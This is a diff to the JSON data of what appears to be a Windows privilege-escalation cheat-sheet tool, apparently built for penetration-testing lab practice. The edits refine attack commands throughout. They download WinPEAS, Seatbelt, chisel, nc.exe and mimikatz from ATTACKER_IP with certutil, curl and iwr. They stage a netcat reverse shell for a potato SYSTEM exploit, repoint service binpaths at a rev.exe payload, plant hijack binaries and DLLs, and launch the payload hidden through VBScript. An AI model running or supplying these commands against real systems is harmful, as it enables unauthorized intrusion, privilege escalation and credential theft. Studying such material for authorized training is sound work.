@@ -15694,8 +15694,8 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Users\\Public\\wp.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Users\\Public\\wp.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "ON THE BOX"
    },
    {
@@ -16260,8 +16260,8 @@
     "useWhen": "you want the SYSTEM shell in a separate listener"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
-    "explanation": "nc.exe first: without it the potato fails with 'CreateProcessAsUser() failed. Error: 2' (file not found) even though it got SYSTEM. Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"for %f in (nc.exe ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
+    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "evil-winrm"
    },
@@ -16280,8 +16280,8 @@
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
-    "explanation": "nc.exe first: without it the potato fails with 'CreateProcessAsUser() failed. Error: 2' (file not found) even though it got SYSTEM. Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"for %f in (nc.exe ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
+    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "Rev shell (cmd)"
    },
@@ -16300,8 +16300,8 @@
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"for %f in (ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
+    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "RDP"
    },
@@ -16624,32 +16624,24 @@
   "description": "Automated enumeration for Windows. WinPEAS is the most comprehensive. Transfer it and run. Focus on colored/highlighted findings.",
   "commands": [
    {
-    "cmd": "whoami /all & systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\" & netstat -ano | findstr LISTENING & sc query state= all | findstr /i \"SERVICE_NAME\" & schtasks /query /fo LIST | findstr \"TaskName\"",
-    "explanation": "Instant situational awareness in one line before you transfer anything: privileges, OS, listening ports, services and scheduled tasks",
+    "cmd": "whoami /all",
+    "explanation": "Instant situational awareness before you transfer anything, one command per line so it runs in cmd and in evil-winrm alike. Privileges and groups - SeImpersonate here goes straight to Potatoes",
     "section": "FIRST LOOK"
    },
    {
-    "cmd": "",
-    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
-    "section": "TRANSFER",
-    "route": "RDP",
-    "env": "kali",
-    "step": true
+    "cmd": "systeminfo | findstr /B /C:\"OS Name\" /C:\"OS Version\"",
+    "explanation": "OS and build",
+    "section": "FIRST LOOK"
    },
    {
-    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
-    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
-    "section": "TRANSFER",
-    "route": "RDP",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "Remmina is not set up"
+    "cmd": "netstat -ano | findstr LISTENING",
+    "explanation": "Listening ports, including localhost-only services the scan never saw",
+    "section": "FIRST LOOK"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
-    "explanation": "On the box: winPEAS from the shared drive",
-    "section": "TRANSFER",
-    "route": "RDP"
+    "cmd": "sc.exe query state= all | findstr /i \"SERVICE_NAME\"",
+    "explanation": "Every service name - sc.exe, because in PowerShell bare sc is Set-Content",
+    "section": "FIRST LOOK"
    }
   ],
   "links": [
@@ -16728,6 +16720,34 @@
   ],
   "alternatives": [
    {
+    "cmd": "schtasks /query /fo LIST | findstr \"TaskName\"",
+    "explanation": "Scheduled task names",
+    "section": "FIRST LOOK"
+   },
+   {
+    "cmd": "",
+    "explanation": "Connect with your Remmina profile (~/evil shared → \\\\tsclient\\evil)",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "step": true
+   },
+   {
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "explanation": "Same session from the command line, ~/evil mapped as \\\\tsclient\\evil",
+    "section": "TRANSFER",
+    "route": "RDP",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "Remmina is not set up"
+   },
+   {
+    "cmd": "copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
+    "explanation": "On the box: winPEAS from the shared drive",
+    "section": "TRANSFER",
+    "route": "RDP"
+   },
+   {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "TRANSFER",
@@ -16746,13 +16766,18 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/winPEASx64.exe C:\\Windows\\Temp\\wp.exe",
     "explanation": "winPEAS from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "curl http://ATTACKER_IP:8081/winPEASx64.exe -o C:\\Windows\\Temp\\wp.exe",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
@@ -16760,9 +16785,21 @@
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "curl is missing too (older than Windows 10)"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "section": "TRANSFER",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)\"",
@@ -16772,7 +16809,19 @@
    {
     "cmd": "start /b C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1",
     "explanation": "Run it in the background to a file, the way the mentor sessions do, and keep enumerating by hand while it runs. Watching it scroll is the time sink",
-    "section": "RUN"
+    "section": "RUN",
+    "route": [
+     "cmd (rev shell)",
+     "RDP"
+    ]
+   },
+   {
+    "cmd": "C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt",
+    "section": "RUN",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ],
+    "explanation": "evil-winrm: run it in the foreground to the file (a few minutes). start /b is cmd-only - in PowerShell start is Start-Process and rejects /b"
    },
    {
     "cmd": "C:\\Windows\\Temp\\wp.exe fast > C:\\Windows\\Temp\\wp.txt",
@@ -16786,7 +16835,10 @@
     "explanation": "PowerUp Invoke-AllChecks - in-memory, focused on service misconfigs and autologon creds",
     "note": "Fileless, so it often survives where the WinPEAS EXE is caught.",
     "section": "RUN",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ],
     "fallback": true,
     "useWhen": "winPEAS is caught by AV - PowerUp runs in memory"
    },
@@ -16835,7 +16887,18 @@
    {
     "cmd": "download C:\\Windows\\Temp\\wp.txt wp.txt",
     "explanation": "Inside evil-winrm: pull the capture back to Kali. From a plain shell use the nc or smbserver route on the File Transfers card",
-    "section": "READ"
+    "section": "READ",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ]
+   },
+   {
+    "cmd": "copy C:\\Windows\\Temp\\wp.txt \\\\tsclient\\evil\\",
+    "section": "READ",
+    "route": [
+     "RDP"
+    ],
+    "explanation": "RDP: the capture lands in ~/evil on Kali through the shared drive"
    },
    {
     "cmd": "peasread wp.txt",
@@ -16868,13 +16931,18 @@
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe",
     "explanation": "Seatbelt from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "SEATBELT",
-    "route": "evil-winrm / rev shell"
+    "route": [
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
+    ]
    },
    {
     "cmd": "curl http://ATTACKER_IP:8081/Seatbelt.exe -o C:\\Windows\\Temp\\sb.exe",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "section": "SEATBELT",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
@@ -16882,9 +16950,21 @@
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe\"",
     "explanation": "The PowerShell form",
     "section": "SEATBELT",
-    "route": "evil-winrm / rev shell",
+    "route": [
+     "cmd (rev shell)"
+    ],
     "fallback": true,
     "useWhen": "curl is missing too (older than Windows 10)"
+   },
+   {
+    "cmd": "iwr http://ATTACKER_IP:8081/Seatbelt.exe -OutFile C:\\Windows\\Temp\\sb.exe",
+    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
+    "section": "SEATBELT",
+    "route": [
+     "PowerShell (evil-winrm)"
+    ],
+    "fallback": true,
+    "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)\"",
@@ -16914,7 +16994,12 @@
   "install": "peasread 2.0 is your own parser (~/peasread, on PATH). It needs the capture on Kali first: nc the file back (Linux) or evil-winrm download (Windows). Usage: peasread <file> [--top 50]. It prints CHECK THESE FIRST with the next command per lead, kernel CVEs last, then writes <file>.clean.txt, .json and .html beside the capture. Replaces peas2json.py and json2html.py.",
   "workflow": true,
   "pickerLabel": "I am on the box via",
-  "pickerAll": "show all"
+  "pickerAll": "show all",
+  "routeOrder": [
+   "cmd (rev shell)",
+   "PowerShell (evil-winrm)",
+   "RDP"
+  ]
  },
  {
   "id": "v4-wpe-read",
@@ -17268,8 +17353,8 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\chisel.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\chisel.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
@@ -17325,7 +17410,7 @@
     "explanation": "accesschk sweep: list services whose configuration is writable by Authenticated Users - the fastest route to a real finding"
    },
    {
-    "cmd": "sc qc <ServiceName>",
+    "cmd": "sc.exe qc <ServiceName>",
     "explanation": "Query one candidate service: read BINARY_PATH_NAME and the SERVICE_START_NAME it runs as"
    },
    {
@@ -17415,12 +17500,12 @@
     "note": "A hit is only exploitable with a writable directory on the path - see the dedicated unquoted-path card."
    },
    {
-    "cmd": "sc config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
+    "cmd": "sc.exe config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
     "explanation": "If the service CONFIG is writable, repoint its binpath at your payload",
     "note": "Overwrites the service binary path - note the original to restore it."
    },
    {
-    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
+    "cmd": "sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
     "explanation": "Restart the service to execute your payload as its account",
     "note": "Needs permission to stop/start it, or a reboot you can trigger."
    }
@@ -17439,7 +17524,7 @@
     "explanation": "Find auto-start services with unquoted paths containing spaces, outside C:\\Windows"
    },
    {
-    "cmd": "sc qc <ServiceName>",
+    "cmd": "sc.exe qc <ServiceName>",
     "explanation": "Verify the config: BINARY_PATH_NAME really has spaces and no quotes"
    },
    {
@@ -17518,7 +17603,7 @@
     "env": "kali"
    },
    {
-    "cmd": "copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc stop <ServiceName> && sc start <ServiceName>",
+    "cmd": "copy Vuln.exe \"C:\\Program Files\\Vuln.exe\" && sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
     "explanation": "Place the binary at the probed path and restart the service to trigger it"
    }
   ],
@@ -17546,7 +17631,7 @@
     "explanation": "Place the DLL where the target looks for it (the missing/hijackable name)"
    },
    {
-    "cmd": "sc stop <ServiceName> && sc start <ServiceName>",
+    "cmd": "sc.exe stop <ServiceName> && sc.exe start <ServiceName>",
     "explanation": "Restart the service to force it to load your DLL"
    }
   ],
@@ -18074,8 +18159,8 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\exploit.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\exploit.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
@@ -18282,8 +18367,8 @@
     "shell": "ps"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "A shell on the box"
    },
@@ -18394,8 +18479,8 @@
     "fallback": true
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
@@ -20035,8 +20120,8 @@
     "shell": "ps"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "A shell on the box"
    },
@@ -20147,8 +20232,8 @@
     "fallback": true
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\mk.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "DUMP",
     "route": "RDP session on the box"
    },
@@ -21283,8 +21368,8 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\sh.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "FROM KALI",
     "fallback": true
    },
@@ -25178,8 +25263,8 @@
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\nc.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\nc.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
@@ -25211,11 +25296,25 @@
     "useWhen": "mshta is blocked - regsvr32 fetches and runs a scriptlet"
    },
    {
-    "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs && cscript C:\\Windows\\Temp\\run.vbs",
-    "explanation": "A small VBScript launcher written with echo, then run with cscript — hidden execution",
     "section": "RUN",
     "fallback": true,
-    "useWhen": "you need rev.exe started hidden from a VBScript"
+    "useWhen": "you need rev.exe started hidden from a VBScript",
+    "cmd": "echo Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0 > C:\\Windows\\Temp\\run.vbs",
+    "explanation": "cmd: write a one-line VBScript that starts rev.exe with no window"
+   },
+   {
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "you are in evil-winrm (PowerShell)",
+    "cmd": "Set-Content C:\\Windows\\Temp\\run.vbs 'Set o=CreateObject(\"Wscript.Shell\"):o.Run \"C:\\Windows\\Temp\\rev.exe\",0'",
+    "explanation": "evil-winrm / PowerShell: the same file - echo there writes each word on its own line"
+   },
+   {
+    "section": "RUN",
+    "fallback": true,
+    "useWhen": "run.vbs is written",
+    "cmd": "cscript C:\\Windows\\Temp\\run.vbs",
+    "explanation": "Run it - separate line, no && (PowerShell rejects &)"
    }
   ],
   "seeAlso": null,
@@ -25345,8 +25444,8 @@
     "fallback": true
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · RDP / cmd"
    },
@@ -25369,8 +25468,8 @@
     "explanation": "Pull the agent from your HTTP server"
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · PowerShell / rev shell"
    },
@@ -25414,8 +25513,8 @@
     "note": "Can fail on large files with 'Could not decrypt NTLM message' - use the iwr line above when it does."
    },
    {
-    "cmd": "cmd /c \"dir C:\\Windows\\Temp\\agent.exe\"",
-    "explanation": "Not there = the download failed or Defender ate it. Running it anyway gives 'Error: 2' (file not found).",
+    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "WIN · evil-winrm"
    },
